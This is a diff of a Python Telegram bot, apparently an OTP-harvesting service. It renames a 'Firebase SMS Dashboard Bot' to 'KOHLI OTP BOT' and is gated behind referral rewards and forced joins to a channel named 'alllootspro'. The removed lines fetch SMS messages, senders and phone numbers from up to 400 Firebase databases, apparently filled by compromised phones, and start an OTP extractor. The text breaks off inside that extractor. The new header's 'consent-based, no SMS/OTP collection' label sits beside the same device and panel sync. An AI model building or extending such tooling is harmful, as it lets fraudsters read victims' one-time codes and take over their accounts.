@@ -1,51 +1,59 @@
 #!/usr/bin/env python3
 """
-Firebase SMS Dashboard Bot — FINAL
-- Multi-Firebase (40)
-- Force Join + Captcha Verification
-- Referral System (1 refer = 3 hours)
-- Channel leave → referrer access revoke
-- Admin unlimited access
-- SMS monitor auto-stop on access revoke
-- SMS monitor idle timeout (10 min no button tap)
-- Admin Gift Access (single user / all users)
+KOHLI OTP BOT — Unified Production Bot
+- Single-service compatible (run via `python -m backend.runner` or standalone)
+- Shared PostgreSQL / SQLite repository (`KohliDatabase`)
+- Force Join (Public + Private + Default channel) + Captcha Verification
+- Referral System + Admin Gift Access + Broadcast + Maintenance Mode
+- Bot-Issued Single-Use Login Keys (`/loginkey`) for Mini App Auth
+- Consent-Based Device Status & Firebase Panel Sync (no SMS/OTP collection)
+- Centralized Telegram Premium Custom Emoji IDs with Safe Fallbacks
 """
 
-import os
-import re
-import json
-import time
+from __future__ import annotations
+
 import asyncio
-import logging
 import gc
+import json
+import logging
+import os
 import random
-from html import escape as html_escape
-from collections import Counter
+import re
+import time
 from datetime import datetime
-from typing import Optional, Dict, List, Tuple, Set
+from html import escape as html_escape
+from typing import Dict, List, Optional, Set
 
 import aiohttp
 from telegram import (
     Bot,
-    Update,
     InlineKeyboardButton,
     InlineKeyboardMarkup,
+    Update,
     WebAppInfo,
 )
+from telegram.error import BadRequest
 from telegram.ext import (
     Application,
-    CommandHandler,
     CallbackQueryHandler,
+    CommandHandler,
+    ContextTypes,
     MessageHandler,
     filters,
-    ContextTypes,
 )
 
+from backend.auth import verify_bot_channel_access
+from backend.firebase_sync import (
+    normalize_firebase_url,
+    probe_firebase_panel,
+    refresh_firebase_metadata,
+)
+from config.premium_emoji_ids import get_emoji_id, strip_tg_emoji_tags, tg_emoji
 from config.settings import get_settings
 from database.db import KohliDatabase
 
 # ============================================================
-# CONFIG
+# CONFIG & SHARED DATABASE
 # ============================================================
 SETTINGS = get_settings()
 BOT_TOKEN = SETTINGS.bot_token
@@ -56,31 +64,20 @@ logging.basicConfig(
     level=logging.INFO,
     format="%(asctime)s | %(levelname)s | %(name)s | %(message)s",
 )
-logger = logging.getLogger("FirebaseSMSBot")
+logger = logging.getLogger("KohliOTPBot")
 
-# ============================================================
-# CONSTANTS
-# ============================================================
 FB_REQUEST_TIMEOUT = 10
-FB_RETRY_MAX = 1
-FB_RETRY_BACKOFF = 1.2
-FB_CLIENTS_MAX_BYTES = 50 * 1024 * 1024
-FB_MESSAGES_LIMIT = 20
 MAX_FIREBASES = 400
 CLEANUP_INTERVAL = 60
-SMS_MONITOR_INTERVAL = 1
-SMS_MONITOR_DURATION = 300
-SMS_MONITOR_IDLE_TIMEOUT = 600  # 10 minutes no button tap → auto stop
 ADMIN_PANEL_EDIT_INTERVAL = 5
 WELCOME_IMAGE_URL = SETTINGS.welcome_image_url
-# Referral
 REFERRAL_HOURS = SETTINGS.referral_hours
 REFERRAL_SECONDS = REFERRAL_HOURS * 3600
+GIFT_ACCESS_MAX_HOURS = 24 * 365
+ACCESS_CHECK_INTERVAL = 30
+ADMIN_DEVICE_REFRESH_INTERVAL = 180
+DEVICES_PER_PAGE = 6
 
-# Gift
-GIFT_ACCESS_MAX_HOURS = 24 * 365  # 1 year max per gift
-
-# Files
 FORCE_JOIN_FILE = os.getenv("FORCE_JOIN_FILE", str(SETTINGS.data_dir / "force_join_channels.json"))
 USER_IDS_FILE = os.getenv("USER_IDS_FILE", str(SETTINGS.data_dir / "bot_users.json"))
 MAINTENANCE_FILE = os.getenv("MAINTENANCE_FILE", str(SETTINGS.data_dir / "maintenance_mode.json"))
@@ -88,6 +85,10 @@ GLOBAL_FB_FILE = os.getenv("GLOBAL_FB_FILE", str(SETTINGS.data_dir / "global_fir
 GLOBAL_DEVICE_CACHE_FILE = os.getenv("GLOBAL_DEVICE_CACHE_FILE", str(SETTINGS.data_dir / "global_devices_cache.json"))
 CAPTCHA_STATE_FILE = os.getenv("CAPTCHA_STATE_FILE", str(SETTINGS.data_dir / "captcha_state.json"))
 REFERRAL_DB_FILE = os.getenv("REFERRAL_DB_FILE", str(SETTINGS.data_dir / "referrals.json"))
+
+DEFAULT_CHANNELS = [
+    {"id": "@alllootspro", "label": "@MAIN CHANNEL", "url": "https://t.me/alllootspro", "is_private": False, "is_default": True},
+]
 
 shared_db = KohliDatabase(
     SETTINGS.db_path,
@@ -98,49 +99,37 @@ shared_db = KohliDatabase(
 )
 shared_db.sync_from_legacy_json()
 
-ACCESS_CHECK_INTERVAL = 30
-ADMIN_DEVICE_REFRESH_INTERVAL = 180
-
-DEFAULT_CHANNELS = [
-    {"id": "@alllootspro", "label": "@MAIN CHANNEL", "url": "https://t.me/alllootspro"},
-]
-
 
 # ============================================================
-# FILE HELPERS
+# SHARED STATE LOAD / SAVE HELPERS
 # ============================================================
-def _parse_channel_items(raw: str):
-    channels = []
-    for item in raw.split(","):
-        item = item.strip()
-        if not item:
-            continue
-        parts = [part.strip() for part in item.split("|", 2)]
-        identifier = parts[0]
-        label = parts[1] if len(parts) > 1 and parts[1] else identifier
-        join_url = parts[2] if len(parts) > 2 and parts[2] else (
-            f"https://t.me/{identifier.lstrip('@')}"
-            if identifier.startswith("@") else "")
-        channels.append({"id": identifier, "label": label, "url": join_url})
-    return channels
-
-
-def _load_required_channels():
+def _load_required_channels() -> List[dict]:
+    channels = shared_db.list_channels(include_private_links=True)
+    if channels:
+        return [
+            {
+                "db_id": ch["id"],
+                "id": ch["chat_id"],
+                "label": ch["title"],
+                "url": ch["invite_link"],
+                "is_private": ch["is_private"],
+                "is_default": ch["is_default"],
+                "bot_verified": ch["bot_verified"],
+            }
+            for ch in channels
+        ]
     db_val = shared_db.get_bot_state("required_channels")
-    if isinstance(db_val, list):
+    if isinstance(db_val, list) and db_val:
         return [item for item in db_val if isinstance(item, dict) and item.get("id")]
-    try:
-        with open(FORCE_JOIN_FILE, "r", encoding="utf-8") as fh:
-            saved = json.load(fh)
-        if isinstance(saved, list):
-            cleaned = [item for item in saved if isinstance(item, dict) and item.get("id")]
-            shared_db.set_bot_state("required_channels", cleaned)
-            return cleaned
-    except (FileNotFoundError, json.JSONDecodeError, OSError):
-        pass
-    defaults = list(DEFAULT_CHANNELS)
-    shared_db.set_bot_state("required_channels", defaults)
-    return defaults
+    for ch in DEFAULT_CHANNELS:
+        shared_db.upsert_channel(
+            chat_id=ch["id"],
+            title=ch["label"],
+            is_private=bool(ch.get("is_private", False)),
+            invite_link=ch.get("url", ""),
+            is_default=bool(ch.get("is_default", True)),
+        )
+    return list(DEFAULT_CHANNELS)
 
 
 def _save_required_channels():
@@ -153,92 +142,57 @@ def _save_required_channels():
             logger.warning("could not save force-join channels: %s", exc)
 
 
-def _load_user_ids():
+def _load_user_ids() -> Set[int]:
     db_users = shared_db.list_users()
-    ids = {int(u["user_id"]) for u in db_users}
-    if ids:
-        return ids
-    try:
-        with open(USER_IDS_FILE, "r", encoding="utf-8") as fh:
-            values = json.load(fh)
-        return {int(value) for value in values}
-    except (FileNotFoundError, json.JSONDecodeError, OSError, TypeError, ValueError):
-        return set()
+    return {int(u["user_id"]) for u in db_users}
 
 
 def _save_user_ids():
     for uid in list(known_users):
         if shared_db.get_user(uid) is None:
             shared_db.upsert_user(uid)
-    if shared_db.mirror_json:
-        try:
-            with open(USER_IDS_FILE, "w", encoding="utf-8") as fh:
-                json.dump(sorted(known_users), fh)
-        except OSError as exc:
-            logger.warning("could not save user ids: %s", exc)
+    shared_db.export_public_state()
 
 
 def _load_maintenance_mode() -> bool:
     db_val = shared_db.get_bot_state("maintenance_mode")
     if isinstance(db_val, dict) and "enabled" in db_val:
         return bool(db_val["enabled"])
-    try:
-        with open(MAINTENANCE_FILE, "r", encoding="utf-8") as fh:
-            saved = json.load(fh)
-        return bool(saved.get("enabled", False)) if isinstance(saved, dict) else bool(saved)
-    except (FileNotFoundError, json.JSONDecodeError, OSError, TypeError):
-        return False
+    return False
 
 
 def _save_maintenance_mode():
-    shared_db.set_bot_state("maintenance_mode", {"enabled": maintenance_mode})
-    if shared_db.mirror_json:
-        try:
-            with open(MAINTENANCE_FILE, "w", encoding="utf-8") as fh:
-                json.dump({"enabled": maintenance_mode}, fh)
-        except OSError as exc:
-            logger.warning("could not save maintenance mode: %s", exc)
+    shared_db.set_bot_state(
+        "maintenance_mode",
+        {"enabled": maintenance_mode},
+        mirror_filename="maintenance_mode.json",
+    )
 
 
 def _load_captcha_enabled() -> bool:
     db_val = shared_db.get_bot_state("captcha_enabled")
     if isinstance(db_val, dict) and "enabled" in db_val:
         return bool(db_val["enabled"])
-    try:
-        with open(CAPTCHA_STATE_FILE, "r", encoding="utf-8") as fh:
-            saved = json.load(fh)
-        return bool(saved.get("enabled", True)) if isinstance(saved, dict) else True
-    except (FileNotFoundError, json.JSONDecodeError, OSError, TypeError):
-        return True
+    return True
 
 
 def _save_captcha_enabled():
-    shared_db.set_bot_state("captcha_enabled", {"enabled": captcha_enabled})
-    if shared_db.mirror_json:
-        try:
-            with open(CAPTCHA_STATE_FILE, "w", encoding="utf-8") as fh:
-                json.dump({"enabled": captcha_enabled}, fh)
-        except OSError as exc:
-            logger.warning("could not save captcha state: %s", exc)
+    shared_db.set_bot_state(
+        "captcha_enabled",
+        {"enabled": captcha_enabled},
+        mirror_filename="captcha_state.json",
+    )
 
 
-def _load_global_firebases():
+def _load_global_firebases() -> List[tuple]:
     saved = shared_db.get_bot_state("global_firebases")
-    if not isinstance(saved, list):
-        try:
-            with open(GLOBAL_FB_FILE, "r", encoding="utf-8") as fh:
-                saved = json.load(fh)
-        except Exception:
-            saved = []
     if not isinstance(saved, list):
         return []
     out = []
     for i, item in enumerate(saved):
         if isinstance(item, dict) and item.get("url"):
-            u = str(item["url"]).strip().rstrip("/")
-            while u.endswith(".json"):
-                u = u[:-5].rstrip("/")
-            if "firebaseio.com" in u or "firebasedatabase.app" in u:
+            u = normalize_firebase_url(str(item["url"]))
+            if u:
                 tag = str(item.get("tag") or f"FB{i + 1}")
                 out.append((u, tag))
     return out
@@ -246,13 +200,7 @@ def _load_global_firebases():
 
 def _save_global_firebases():
     payload = [{"url": url, "tag": tag} for url, tag in global_fb_list]
-    shared_db.set_bot_state("global_firebases", payload)
-    if shared_db.mirror_json:
-        try:
-            with open(GLOBAL_FB_FILE, "w", encoding="utf-8") as fh:
-                json.dump(payload, fh, ensure_ascii=False, indent=2)
-        except OSError as exc:
-            logger.warning("could not save global firebases: %s", exc)
+    shared_db.set_bot_state("global_firebases", payload, mirror_filename="global_firebases.json")
 
 
 def _retag_global_firebases():
@@ -260,110 +208,115 @@ def _retag_global_firebases():
     global_fb_list = [(url, f"FB{i + 1}") for i, (url, _) in enumerate(global_fb_list)]
 
 
-# ============================================================
-# GLOBAL STATE
-# ============================================================
-REQUIRED_CHANNELS = _load_required_channels()
-maintenance_mode = _load_maintenance_mode()
-captcha_enabled = _load_captcha_enabled()
-global_fb_list = _load_global_firebases()
-_last_refresh_time: float = time.monotonic()
+def _load_global_device_cache() -> dict:
+    saved = shared_db.get_bot_state("global_device_cache")
+    if isinstance(saved, dict) and isinstance(saved.get("devices"), dict):
+        saved.setdefault("per_fb", {})
+        return saved
+    return {"devices": {}, "online_count": 0, "offline_count": 0, "per_fb": {}, "updated_at": ""}
 
-known_users = _load_user_ids()
-user_access_state: Dict[int, bool] = {}
-verified_access_users: Set[int] = set()
 
-# ---- Referral DB ----
-_referral_lock = asyncio.Lock()
+def _save_global_device_cache(cache: dict):
+    shared_db.set_bot_state("global_device_cache", cache, mirror_filename="global_devices_cache.json")
+    shared_db.sync_telemetry_for_enrolled((cache or {}).get("devices") or {})
 
 
 def _load_referral_db() -> Dict[str, dict]:
-    db_users = shared_db.list_users()
-    if db_users:
-        out: Dict[str, dict] = {}
-        for u in db_users:
-            out[str(u["user_id"])] = {
-                "access_expires_at": float(u.get("access_expires_at") or 0.0),
-                "referrals": list(u.get("referrals") or []),
-                "referred_by": u.get("referred_by"),
-                "referral_count": int(u.get("referral_count") or 0),
-                "expired_notified": False,
-                "cooldown_until": 0.0,
-                "captcha_verified": bool(u.get("captcha_verified")),
-            }
-        return out
-    try:
-        with open(REFERRAL_DB_FILE, "r", encoding="utf-8") as fh:
-            data = json.load(fh)
-        if isinstance(data, dict):
-            return data
-    except (FileNotFoundError, json.JSONDecodeError, OSError, TypeError):
-        pass
-    return {}
+    out: Dict[str, dict] = {}
+    for u in shared_db.list_users():
+        out[str(u["user_id"])] = {
+            "access_expires_at": float(u.get("access_expires_at") or 0.0),
+            "referrals": list(u.get("referrals") or []),
+            "referred_by": u.get("referred_by"),
+            "referral_count": int(u.get("referral_count") or 0),
+            "expired_notified": False,
+            "cooldown_until": 0.0,
+            "captcha_verified": bool(u.get("captcha_verified")),
+        }
+    return out
 
 
 def _save_referral_db():
-    if shared_db.mirror_json:
-        try:
-            with open(REFERRAL_DB_FILE, "w", encoding="utf-8") as fh:
-                json.dump(REFERRAL_DB, fh, ensure_ascii=False, indent=2)
-        except OSError as exc:
-            logger.warning("could not save referral db: %s", exc)
+    shared_db.export_public_state()
 
 
+# ============================================================
+# RUNTIME STATE
+# ============================================================
+REQUIRED_CHANNELS: List[dict] = _load_required_channels()
+maintenance_mode: bool = _load_maintenance_mode()
+captcha_enabled: bool = _load_captcha_enabled()
+global_fb_list: List[tuple] = _load_global_firebases()
+global_device_cache: dict = _load_global_device_cache()
+_last_refresh_time: float = time.monotonic()
+
+known_users: Set[int] = _load_user_ids()
+user_access_state: Dict[int, bool] = {}
+verified_access_users: Set[int] = {
+    int(u["user_id"]) for u in shared_db.list_users() if u.get("captcha_verified")
+}
 REFERRAL_DB: Dict[str, dict] = _load_referral_db()
+_referral_lock = asyncio.Lock()
 
-_PHONE_PATTERNS = [
-    re.compile(r'\b(?:\+91|91|0)?([6-9]\d{9})\b'),
-    re.compile(r'\b(?:phone|mobile|number)[\s:]*([6-9]\d{9})\b', re.IGNORECASE),
-    re.compile(r'[^0-9]([6-9]\d{9})[^0-9]'),
-    re.compile(r'(\+91[-\s]?[6-9][0-9]{9})'),
-    re.compile(r'(?:\b91)([6-9][0-9]{9})\b'),
-    re.compile(r'(?:^|\s|:)([6-9][0-9]{9})(?:\s|$|\.)'),
-]
+user_sessions: Dict[int, dict] = {}
+admin_panel_live_tasks: Dict[int, asyncio.Task] = {}
+bot_instance: Optional[Bot] = None
+BOT_USERNAME: str = "KohliOTPBot"
 
 
-# ============================================================
-# REFERRAL HELPERS
-# ============================================================
-def _ensure_user_record(user_id: int) -> dict:
-    uid = str(user_id)
-    if uid not in REFERRAL_DB:
-        REFERRAL_DB[uid] = {
-            "access_expires_at": 0.0,
-            "referrals": [],
-            "referred_by": None,
-            "referral_count": 0,
-            "expired_notified": False,
-            "cooldown_until": 0.0,
-            "captcha_verified": False,
-        }
-    else:
-        rec = REFERRAL_DB[uid]
-        rec.setdefault("access_expires_at", 0.0)
-        rec.setdefault("referrals", [])
-        rec.setdefault("referred_by", None)
-        rec.setdefault("referral_count", len(rec.get("referrals", [])))
-        rec.setdefault("expired_notified", False)
-        rec.setdefault("cooldown_until", 0.0)
-        rec.setdefault("captcha_verified", False)
-    return REFERRAL_DB[uid]
+def _is_admin(uid: int) -> bool:
+    return shared_db.is_admin(uid)
 
 
 def _sync_runtime_flags_from_db():
-    """Keep in-memory bot flags synchronized with updates made via the Mini App."""
-    global maintenance_mode, captcha_enabled
+    """Keep bot memory synchronized with updates made via the Mini App Admin Panel."""
+    global maintenance_mode, captcha_enabled, REQUIRED_CHANNELS, global_fb_list, global_device_cache
     maint = shared_db.get_bot_state("maintenance_mode")
     if isinstance(maint, dict) and "enabled" in maint:
         maintenance_mode = bool(maint["enabled"])
     cap = shared_db.get_bot_state("captcha_enabled")
     if isinstance(cap, dict) and "enabled" in cap:
         captcha_enabled = bool(cap["enabled"])
+    REQUIRED_CHANNELS = _load_required_channels()
+    global_fb_list = _load_global_firebases()
+    global_device_cache = _load_global_device_cache()
+    for u in shared_db.list_users():
+        known_users.add(int(u["user_id"]))
+
+
+# ============================================================
+# REFERRAL & ACCESS HELPERS
+# ============================================================
+def _ensure_user_record(user_id: int) -> dict:
+    uid = str(user_id)
+    if uid not in REFERRAL_DB:
+        db_u = shared_db.get_user(user_id)
+        if db_u:
+            REFERRAL_DB[uid] = {
+                "access_expires_at": float(db_u.get("access_expires_at") or 0.0),
+                "referrals": list(db_u.get("referrals") or []),
+                "referred_by": db_u.get("referred_by"),
+                "referral_count": int(db_u.get("referral_count") or 0),
+                "expired_notified": False,
+                "cooldown_until": 0.0,
+                "captcha_verified": bool(db_u.get("captcha_verified")),
+            }
+        else:
+            REFERRAL_DB[uid] = {
+                "access_expires_at": 0.0,
+                "referrals": [],
+                "referred_by": None,
+                "referral_count": 0,
+                "expired_notified": False,
+                "cooldown_until": 0.0,
+                "captcha_verified": False,
+            }
+    return REFERRAL_DB[uid]
 
 
 def get_remaining_seconds(user_id: int) -> float:
-    if user_id in ADMIN_IDS:
-        return float('inf')
+    if _is_admin(user_id):
+        return float("inf")
     rec = _ensure_user_record(user_id)
     db_user = shared_db.get_user(user_id)
     if db_user is not None:
@@ -374,23 +327,22 @@ def get_remaining_seconds(user_id: int) -> float:
 
 
 def has_access(user_id: int) -> bool:
-    if user_id in ADMIN_IDS:
+    if _is_admin(user_id):
         return True
     return get_remaining_seconds(user_id) > 0
 
 
 def format_remaining_time(user_id: int) -> str:
-    if user_id in ADMIN_IDS:
-        return "Unlimited ♾️"
+    if _is_admin(user_id):
+        return "Unlimited"
     remaining = get_remaining_seconds(user_id)
     if remaining <= 0:
         return "Expired"
     total_minutes = int(remaining // 60)
-    hours = total_minutes // 60
-    minutes = total_minutes % 60
+    hours, minutes = divmod(total_minutes, 60)
     if hours > 0 and minutes > 0:
         return f"{hours}h {minutes}m"
-    elif hours > 0:
+    if hours > 0:
         return f"{hours}h"
     return f"{minutes}m"
 
@@ -399,12 +351,8 @@ def grant_access(user_id: int, seconds: int):
     rec = _ensure_user_record(user_id)
     now = time.time()
     current = rec.get("access_expires_at", 0.0)
-    if current < now:
-        rec["access_expires_at"] = now + seconds
-    else:
-        rec["access_expires_at"] = current + seconds
+    rec["access_expires_at"] = (now + seconds) if current < now else (current + seconds)
     rec["expired_notified"] = False
-    _save_referral_db()
     shared_db.upsert_user(
         user_id,
         access_expires_at=rec["access_expires_at"],
@@ -417,19 +365,14 @@ def grant_access(user_id: int, seconds: int):
         message=f"Access extended. Remaining: {format_remaining_time(user_id)}.",
         category="success",
     )
-    shared_db.log_activity(
-        user_id=user_id,
-        action="bot_access_granted",
-        target=f"+{seconds}s",
-        source="bot",
-    )
+    shared_db.log_activity(user_id=user_id, action="bot_access_granted", target=f"+{seconds}s", source="bot")
+    _save_referral_db()
 
 
 def revoke_access(user_id: int):
     rec = _ensure_user_record(user_id)
     rec["access_expires_at"] = 0.0
     rec["expired_notified"] = False
-    _save_referral_db()
     shared_db.upsert_user(user_id, access_expires_at=0.0)
     shared_db.create_notification(
         user_id=user_id,
@@ -437,21 +380,17 @@ def revoke_access(user_id: int):
         message="Your panel access was revoked.",
         category="warning",
     )
-    shared_db.log_activity(
-        user_id=user_id,
-        action="bot_access_revoked",
-        target=str(user_id),
-        source="bot",
-    )
+    shared_db.log_activity(user_id=user_id, action="bot_access_revoked", target=str(user_id), source="bot")
+    _save_referral_db()
 
 
 async def process_referral(referrer_id: int, referred_id: int) -> dict:
     async with _referral_lock:
         if referrer_id == referred_id:
             return {"success": False, "reason": "self_referral"}
-        if referrer_id in ADMIN_IDS:
+        if _is_admin(referrer_id):
             return {"success": False, "reason": "admin_referrer"}
-        if str(referrer_id) not in REFERRAL_DB:
+        if shared_db.get_user(referrer_id) is None and str(referrer_id) not in REFERRAL_DB:
             return {"success": False, "reason": "invalid_referrer"}
         ref_rec = _ensure_user_record(referrer_id)
         new_rec = _ensure_user_record(referred_id)
@@ -461,15 +400,11 @@ async def process_referral(referrer_id: int, referred_id: int) -> dict:
             return {"success": False, "reason": "duplicate"}
         now = time.time()
         current_expiry = ref_rec.get("access_expires_at", 0.0)
-        if current_expiry < now:
-            ref_rec["access_expires_at"] = now + REFERRAL_SECONDS
-        else:
-            ref_rec["access_expires_at"] = current_expiry + REFERRAL_SECONDS
+        ref_rec["access_expires_at"] = (now + REFERRAL_SECONDS) if current_expiry < now else (current_expiry + REFERRAL_SECONDS)
         ref_rec["expired_notified"] = False
         ref_rec.setdefault("referrals", []).append(referred_id)
         ref_rec["referral_count"] = len(ref_rec["referrals"])
         new_rec["referred_by"] = referrer_id
-        _save_referral_db()
         shared_db.upsert_user(
             referrer_id,
             access_expires_at=ref_rec["access_expires_at"],
@@ -489,547 +424,47 @@ async def process_referral(referrer_id: int, referred_id: int) -> dict:
             target=str(referred_id),
             source="bot",
         )
-        return {
-            "success": True,
-            "reason": "ok",
-            "referrer_remaining": format_remaining_time(referrer_id),
-        }
+        _save_referral_db()
+        return {"success": True, "reason": "ok", "referrer_remaining": format_remaining_time(referrer_id)}
 
 
 async def check_referred_user_left(referred_id: int):
-    """When a referred user leaves channel, revoke referrer's access too."""
     try:
-        uid = str(referred_id)
-        if uid not in REFERRAL_DB:
-            return None
-        rec = REFERRAL_DB[uid]
+        rec = _ensure_user_record(referred_id)
         referrer_id = rec.get("referred_by")
         if not referrer_id:
             return None
-        referrer_uid = str(referrer_id)
-        if referrer_uid not in REFERRAL_DB:
-            return None
-        ref_rec = REFERRAL_DB[referrer_uid]
+        ref_rec = _ensure_user_record(int(referrer_id))
         if referred_id not in ref_rec.get("referrals", []):
             return None
-        ref_rec["referrals"] = [
-            r for r in ref_rec.get("referrals", []) if r != referred_id
-        ]
+        ref_rec["referrals"] = [r for r in ref_rec.get("referrals", []) if r != referred_id]
         ref_rec["referral_count"] = len(ref_rec["referrals"])
-        revoke_access(referrer_id)
+        revoke_access(int(referrer_id))
         rec["referred_by"] = None
-        _save_referral_db()
-        logger.info(
-            "[REFERRAL] User %s left channel → referrer %s access revoked",
-            referred_id, referrer_id
+        shared_db.upsert_user(
+            int(referrer_id),
+            referral_count=ref_rec["referral_count"],
+            referrals=ref_rec["referrals"],
         )
-        return referrer_id
+        shared_db.upsert_user(referred_id, referred_by=None)
+        _save_referral_db()
+        return int(referrer_id)
     except Exception as exc:
-        logger.error("[REFERRAL] check_referred_user_left error: %s", exc)
+        logger.error("check_referred_user_left error: %s", exc)
         return None
 
 
 # ============================================================
-# FIREBASE HELPERS
+# FIREBASE METADATA REFRESH (SHARED ENGINE)
 # ============================================================
-def normalize_fb_url(url: str) -> Optional[str]:
-    try:
-        if not url or not isinstance(url, str):
-            return None
-        u = url.strip()
-        if not u.startswith("http"):
-            return None
-        if "firebaseio.com" not in u and "firebasedatabase.app" not in u:
-            return None
-        u = u.rstrip("/")
-        while u.endswith(".json"):
-            u = u[:-5].rstrip("/")
-        return u
-    except Exception:
-        return None
-
-
-def _load_global_device_cache():
-    saved = shared_db.get_bot_state("global_device_cache")
-    if isinstance(saved, dict) and isinstance(saved.get("devices"), dict):
-        saved.setdefault("per_fb", {})
-        return saved
-    try:
-        with open(GLOBAL_DEVICE_CACHE_FILE, "r", encoding="utf-8") as fh:
-            saved = json.load(fh)
-        if not isinstance(saved, dict) or not isinstance(saved.get("devices"), dict):
-            return {"devices": {}, "online_count": 0, "offline_count": 0,
-                    "per_fb": {}, "updated_at": ""}
-        if "per_fb" not in saved:
-            saved["per_fb"] = {}
-        return saved
-    except (FileNotFoundError, json.JSONDecodeError, OSError, TypeError):
-        return {"devices": {}, "online_count": 0, "offline_count": 0,
-                "per_fb": {}, "updated_at": ""}
-
-
-def _save_global_device_cache(cache):
-    shared_db.set_bot_state("global_device_cache", cache)
-    shared_db.sync_telemetry_for_enrolled((cache or {}).get("devices") or {})
-    if shared_db.mirror_json:
-        try:
-            tmp = f"{GLOBAL_DEVICE_CACHE_FILE}.tmp"
-            with open(tmp, "w", encoding="utf-8") as fh:
-                json.dump(cache, fh, ensure_ascii=False)
-            os.replace(tmp, GLOBAL_DEVICE_CACHE_FILE)
-        except OSError as exc:
-            logger.warning("could not save device cache: %s", exc)
-
-
-global_device_cache = _load_global_device_cache()
-
-
-def fb_host_short(url: str) -> str:
-    try:
-        s = url.replace("https://", "").replace("http://", "")
-        s = s.replace(".firebaseio.com", "").replace(".firebasedatabase.app", "")
-        return s.split(".")[0][:30]
-    except Exception:
-        return url[:30]
-
-
-def build_fb_endpoint(base_url: str, path: str = "", query: str = "") -> str:
-    base = base_url.rstrip("/")
-    p = (path or "").strip("/")
-    q = (query or "").strip().lstrip("?")
-    url = f"{base}/{p}/.json" if p else f"{base}/.json"
-    if q:
-        url += f"?{q}"
-    return url
-
-
-async def fb_get_json(session, url, *, timeout=FB_REQUEST_TIMEOUT,
-                      max_bytes=FB_CLIENTS_MAX_BYTES, retries=FB_RETRY_MAX):
-    last_err = ""
-    for attempt in range(retries + 1):
-        try:
-            async with session.get(url, timeout=aiohttp.ClientTimeout(total=timeout)) as resp:
-                status = resp.status
-                if status == 413:
-                    return None, "TOO_LARGE", "HTTP 413"
-                cl = resp.headers.get("Content-Length")
-                if cl and cl.isdigit() and int(cl) > max_bytes:
-                    return None, "TOO_LARGE", f"CL {cl}"
-                body = b""
-                async for chunk in resp.content.iter_chunked(8192):
-                    body += chunk
-                    if len(body) > max_bytes:
-                        return None, "TOO_LARGE", "too big"
-                text = body.decode("utf-8", errors="ignore").strip()
-                if status in (401, 403):
-                    return None, "ACCESS_DENIED", f"HTTP {status}"
-                if status == 404:
-                    return None, "NOT_FOUND", "HTTP 404"
-                if status in (408, 504):
-                    last_err = f"HTTP {status}"
-                    if attempt < retries:
-                        await asyncio.sleep(FB_RETRY_BACKOFF ** attempt)
-                        continue
-                    return None, "TIMEOUT", last_err
-                if status == 429 or 500 <= status < 600:
-                    last_err = f"HTTP {status}"
-                    if attempt < retries:
-                        await asyncio.sleep(FB_RETRY_BACKOFF ** attempt)
-                        continue
-                    return None, "HTTP_ERROR", last_err
-                if status >= 400:
-                    return None, "HTTP_ERROR", f"HTTP {status}"
-                if not text or text == "null":
-                    return None, "EMPTY_DATA", "null/empty"
-                try:
-                    data = json.loads(text)
-                except json.JSONDecodeError:
-                    return None, "INVALID_JSON", "json decode"
-                if data is None:
-                    return None, "EMPTY_DATA", "null"
-                return data, "SUCCESS", ""
-        except asyncio.TimeoutError:
-            last_err = "timeout"
-            if attempt < retries:
-                await asyncio.sleep(FB_RETRY_BACKOFF ** attempt)
-                continue
-            return None, "TIMEOUT", last_err
-        except aiohttp.ClientError as e:
-            last_err = f"{type(e).__name__}"
-            if attempt < retries:
-                await asyncio.sleep(FB_RETRY_BACKOFF ** attempt)
-                continue
-            return None, "CONNECTION_ERROR", last_err
-        except Exception as e:
-            return None, "OTHER_ERROR", str(e)[:80]
-    return None, "OTHER_ERROR", last_err or "retries exhausted"
-
-
-def _get_device_name(info, cid):
-    if not isinstance(info, dict):
-        return cid
-    for key in ("modelName", "model", "deviceName", "name"):
-        v = info.get(key)
-        if v and str(v).strip() and str(v) != "-":
-            return str(v).strip()
-    return cid
-
-
-def _get_mob_no(info):
-    if not isinstance(info, dict):
-        return ""
-    raw = (info.get("mobNo") or info.get("mob_no") or info.get("mobile")
-           or info.get("phoneNumber") or info.get("phone") or "")
-    if not raw:
-        return ""
-    digits = re.sub(r"\D", "", str(raw))
-    if len(digits) == 12 and digits.startswith("91"):
-        digits = digits[2:]
-    elif len(digits) == 11 and digits.startswith("0"):
-        digits = digits[1:]
-    if len(digits) == 10 and digits[0] in "6789":
-        return digits
-    return ""
-
-
-def _newest_messages(msgs, limit=FB_MESSAGES_LIMIT):
-    if not isinstance(msgs, dict):
-        return []
-    try:
-        keys = sorted(msgs.keys(), key=lambda x: int(x), reverse=True)
-    except (TypeError, ValueError):
-        keys = list(msgs.keys())[::-1]
-    return [msgs[k] for k in keys[:limit] if isinstance(msgs.get(k), dict)]
-
-
-def _newest_with_keys(msgs, limit=FB_MESSAGES_LIMIT):
-    if isinstance(msgs, list):
-        out = []
-        for i, value in list(enumerate(msgs))[-limit:][::-1]:
-            if isinstance(value, dict):
-                out.append((str(i), value))
-        return out
-    if not isinstance(msgs, dict):
-        return []
-
-    def _sort_token(k):
-        s = str(k)
-        try:
-            return (0, int(s), "")
-        except (TypeError, ValueError):
-            return (1, 0, s)
-
-    keys = sorted(msgs.keys(), key=_sort_token, reverse=True)
-    out = []
-    for k in keys[:limit]:
-        v = msgs.get(k)
-        if isinstance(v, dict):
-            out.append((str(k), v))
-    return out
-
-
-def _extract_msg_body(m: dict) -> str:
-    if not isinstance(m, dict):
-        return ""
-    for key in ("body", "message", "msg", "text", "content",
-                "sms", "smsBody", "messageBody", "SMS", "msgBody"):
-        v = m.get(key)
-        if v is not None and str(v).strip():
-            return str(v).strip()
-    return ""
-
-
-def _extract_msg_sender(m: dict) -> str:
-    if not isinstance(m, dict):
-        return "Unknown"
-    for key in ("sender", "from", "address", "number", "phone",
-                "phoneNumber", "mobile", "mobNo", "src", "originator",
-                "senderNumber", "fromNumber"):
-        v = m.get(key)
-        if v is not None and str(v).strip():
-            return str(v).strip()
-    return "Unknown"
-
-
-def _extract_msg_time(m: dict, fallback_key: str = "") -> str:
-    if isinstance(m, dict):
-        for key in ("time", "timestamp", "date", "receivedTime", "received_at",
-                    "sentTime", "dateTime", "createdAt"):
-            v = m.get(key)
-            if v is not None and str(v).strip():
-                return _format_time(v)
-    if fallback_key:
-        return _format_time(fallback_key)
-    return "Unknown"
-
-
-def _extract_otp(body: str) -> Optional[str]:
-    if not body:
-        return None
-    text = str(body).replace("\u200b", " ").replace("\u00a0", " ")
-    
-    # Universal TEST code detection conditions
